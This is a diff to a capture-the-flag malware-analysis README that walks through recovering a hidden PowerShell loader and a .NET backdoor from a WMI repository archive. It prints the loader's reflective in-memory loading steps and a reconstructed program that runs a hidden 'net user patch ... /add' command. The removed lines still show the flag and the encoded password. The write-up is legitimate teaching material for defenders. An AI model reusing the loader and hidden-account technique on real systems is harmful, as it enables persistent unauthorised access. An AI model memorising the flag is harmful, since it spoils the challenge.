@@ -1,8 +1,8 @@
-# Reverse Engineering `attachments-1784136288483.zip`
+# 🔍 Reverse Engineering `attachments-1784136288483.zip`
 
 > A beginner-friendly static-analysis walkthrough for recovering a flag from a Windows WMI repository.
 
-## Overview
+## 🧭 Overview
 
 This challenge starts with a ZIP archive found at:
 
@@ -12,15 +12,11 @@ This challenge starts with a ZIP archive found at:
 
 At first glance, the archive does not contain a normal executable. Instead, it contains files associated with the Windows WMI repository. One of those files contains an encoded PowerShell loader. The loader reconstructs a hidden .NET executable in memory, and that executable creates a local Windows user using a Base64-encoded value.
 
-The final flag is:
-
-```text
-THM{P4tch_op3ned_th3_BacKd00r}
-```
+The final flag is intentionally omitted to prevent direct copy-pasting. Follow the final decoding step locally to recover it.
 
 The analysis below is static. The reconstructed executable is never run.
 
-## Safety First
+## ⚠️ Safety First
 
 The archive contains a suspicious payload. Do not double-click the archive or execute the extracted binary.
 
@@ -35,7 +31,7 @@ The commands in this README only:
 
 The payload is deliberately written to behave like a backdoor. It attempts to create a Windows account named `patch`, so executing it could modify a Windows system.
 
-## Requirements
+## 🧰 Requirements
 
 The analysis was performed from a Linux shell. The following tools are useful:
 
@@ -55,7 +51,7 @@ xxd
 
 Most are available by default on common security distributions. `rabin2` is part of the radare2 toolset and is optional.
 
-## 1. Check the Archive
+## 1. 📦 Check the Archive
 
 Start by confirming that the archive exists:
 
@@ -89,7 +85,7 @@ Zip archive data, at least v2.0 to extract, compression method=deflate
 
 The archive is a regular ZIP file. The fact that it uses Deflate compression is normal for ZIP files and is unrelated to the hidden payload discovered later.
 
-## 2. List the Archive Without Extracting It
+## 2. 📋 List the Archive Without Extracting It
 
 Use `unzip -l` to display the contents:
 
@@ -123,7 +119,7 @@ These names are unusual for a normal attachment. They resemble the files used by
 
 The largest file is `OBJECTS.DATA`, so it is the best starting point for string analysis.
 
-## 3. Extract Into a Temporary Directory
+## 3. 🗂️ Extract Into a Temporary Directory
 
 Create a temporary directory and extract the archive there:
 
@@ -157,7 +153,7 @@ du -sh "$CACHE_DIR"
 
 The extracted data is approximately 29 MB in total.
 
-## 4. Search for Interesting Strings
+## 4. 🔎 Search for Interesting Strings
 
 Use the `strings` command against `OBJECTS.DATA`:
 
@@ -192,7 +188,7 @@ This command is suspicious for several reasons:
 
 Hidden, encoded PowerShell is commonly used to conceal malicious activity, although it can also be used by legitimate administrative scripts. The next step is to decode it and inspect what it does.
 
-## 5. Decode the PowerShell Loader
+## 5. 🧩 Decode the PowerShell Loader
 
 PowerShell encoded commands are commonly encoded as UTF-16LE text and then Base64-encoded. The following command extracts and decodes the first PowerShell command:
 
@@ -264,9 +260,9 @@ while($r -gt 0){
 ) | Out-Null
 ```
 
-## 6. Understand the PowerShell Loader
+## 6. 🧠 Understand the PowerShell Loader
 
-### Read a WMI property
+### 📚 Read a WMI property
 
 ```powershell
 ([WmiClass]'ROOT\cimv2:Win32_HardwareTelemetry')
@@ -282,7 +278,7 @@ Properties['ConfigData'].Value
 
 The `ConfigData` property contains the next layer of the payload.
 
-### Decode Base64
+### 🔐 Decode Base64
 
 ```powershell
 [Convert]::FromBase64String($file)
@@ -290,7 +286,7 @@ The `ConfigData` property contains the next layer of the payload.
 
 This converts the Base64 text stored in `ConfigData` into raw binary bytes.
 
-### Decompress Deflate data
+### 🗜️ Decompress Deflate data
 
 ```powershell
 New-Object IO.Compression.DeflateStream(...)
@@ -316,7 +312,7 @@ while($r -gt 0) { ... }
 
 The loop continues until no bytes remain.
 
-### Load the executable in memory
+### 💾 Load the executable in memory
 
 ```powershell
 [Reflection.Assembly]::Load($o.ToArray())
@@ -324,7 +320,7 @@ The loop continues until no bytes remain.
 
 The decompressed bytes are treated as a .NET assembly. The assembly is loaded directly from memory instead of being saved as a normal executable file.
 
-### Invoke the entry point
+### ▶️ Invoke the entry point
 
 ```powershell
 .EntryPoint.Invoke(...)
@@ -350,7 +346,7 @@ In-memory .NET assembly
 Invoke Main()
 ```
 
-## 7. Extract the Compressed Payload
+## 7. 🧪 Extract the Compressed Payload
 
 The `ConfigData` value is visible as a long Base64 string in `OBJECTS.DATA`. The following command extracts the first matching payload and decompresses it:
 
@@ -422,7 +418,7 @@ PE32 executable, Intel 80386, Mono/.Net assembly
 
 This confirms that the PowerShell loader successfully reconstructed the embedded executable.
 
-## 8. Inspect the Payload Without Running It
+## 8. 🛡️ Inspect the Payload Without Running It
 
 Extract normal ASCII strings:
 
@@ -456,7 +452,7 @@ These strings suggest that the payload:
 
 The filename `updates.exe` is also suspicious because it is designed to look like a legitimate update utility.
 
-## 9. Extract UTF-16LE Strings
+## 9. 🔤 Extract UTF-16LE Strings
 
 The important Windows command is stored as UTF-16LE, so normal `strings` output does not show it cleanly. Use:
 
@@ -474,11 +470,11 @@ The important output is:
 ```text
 bytelotusdc
 cmd.exe
-/c net user patch VEhNe1A0dGNoX29wM25lZF90aDNfQmFjS2QwMHJ9 /add
+/c net user patch <encoded value omitted> /add
 Execution halted: Environment mismatch.
 ```
 
-## 10. Reconstruct the .NET Program Logic
+## 10. 🧱 Reconstruct the .NET Program Logic
 
 The available strings and .NET metadata allow us to reconstruct the important behavior:
 
@@ -494,8 +490,7 @@ if (!Environment.MachineName.Equals(
 ProcessStartInfo startInfo = new ProcessStartInfo();
 startInfo.FileName = "cmd.exe";
 startInfo.Arguments =
-    "/c net user patch " +
-    "VEhNe1A0dGNoX29wM25lZF90aDNfQmFjS2QwMHJ9 /add";
+    "/c net user patch <encoded value from the artifact> /add";
 startInfo.WindowStyle = ProcessWindowStyle.Hidden;
 startInfo.CreateNoWindow = true;
 
@@ -504,7 +499,7 @@ Process.Start(startInfo);
 
 This is a conceptual reconstruction, not source code recovered directly from the executable.
 
-### Machine-name check
+### 🖥️ Machine-name check
 
 The payload compares the current machine name against:
 
@@ -520,7 +515,7 @@ Execution halted: Environment mismatch.
 
 This is an environment guard. It prevents the binary from executing successfully on a different computer.
 
-### Hidden process execution
+### 🕵️ Hidden process execution
 
 The payload launches:
 
@@ -541,19 +536,12 @@ The command has these parts:
 
 The process is configured with a hidden window and no visible console. That makes the activity less obvious to a user.
 
-## 11. Decode the Final Value
+## 11. 🎯 Decode the Final Value
 
-The value passed as the password is:
-
-```text
-VEhNe1A0dGNoX29wM25lZF90aDNfQmFjS2QwMHJ9
-```
-
-Decode it with:
+The executable contains a Base64-encoded value passed as the password. Extract that value from the UTF-16LE string output, then decode it locally with:
 
 ```bash
-printf '%s' \
-  'VEhNe1A0dGNoX29wM25lZF90aDNfQmFjS2QwMHJ9' |
+printf '%s' '<paste the extracted Base64 value here>' |
   base64 -d
 
 printf '\n'
@@ -566,13 +554,9 @@ Explanation:
 - `base64 -d` decodes it.
 - The final `printf` adds a newline so the terminal prompt appears on a new line.
 
-Decoded result:
+The decoded output is the flag. It is intentionally not reproduced in this README.
 
-```text
-THM{P4tch_op3ned_th3_BacKd00r}
-```
-
-## 12. Inspect PE Metadata
+## 12. 🧾 Inspect PE Metadata
 
 If `rabin2` is installed, inspect the executable metadata:
 
@@ -626,7 +610,7 @@ The executable contains normal PE sections such as:
 
 The `.text` section contains the .NET metadata and code, `.rsrc` contains resources such as version information, and `.reloc` contains relocation data.
 
-## 13. Optional Binary Inspection
+## 13. 🧬 Optional Binary Inspection
 
 To inspect the Unicode command directly:
 
@@ -655,7 +639,7 @@ This is useful for understanding how UTF-16LE stores characters. For example, th
 
 That is why ordinary ASCII string extraction does not show all Windows strings correctly.
 
-## 14. Validate That the WMI Data Is Repeated
+## 14. 🔁 Validate That the WMI Data Is Repeated
 
 Search for the WMI class name and property:
 
@@ -682,7 +666,7 @@ Options:
 
 The important result is that the WMI class and property are stored inside `OBJECTS.DATA`, confirming that the PowerShell loader is reading from the supplied repository rather than from an external network location.
 
-## 15. Archive and Payload Hashes
+## 15. #️⃣ Archive and Payload Hashes
 
 Hashing is useful for documenting exactly which files were analyzed:
 
@@ -700,7 +684,7 @@ The reconstructed payload’s hash from this analysis was:
 
 Hash values allow another analyst to confirm that they are working with the same extracted artifact.
 
-## Final Analysis
+## 🧩 Final Analysis
 
 The archive is a Windows WMI repository containing a concealed multi-stage payload:
 
@@ -738,12 +722,12 @@ Create local user: patch
 Decode embedded Base64 value
         |
         v
-Flag recovered
+Flag recovered locally from the final Base64 decoding step
 ```
 
 The payload behaves like a backdoor because it silently creates a local account. The use of WMI storage, encoded PowerShell, compression, reflection, a machine-name guard, and hidden process execution are all techniques intended to conceal the payload and limit where it runs.
 
-## Lessons Learned
+## 🎓 Lessons Learned
 
 - Always inspect archive contents before opening files.
 - File names such as `OBJECTS.DATA` can reveal the underlying platform.
@@ -755,4 +739,3 @@ The payload behaves like a backdoor because it silently creates a local account.
 - `net user ... /add` is a common Windows persistence technique.
 - Static analysis is safer than executing an unknown payload.
 - A flag may appear as a password, command argument, or other seemingly unrelated string rather than as an obvious `flag.txt` file.
-
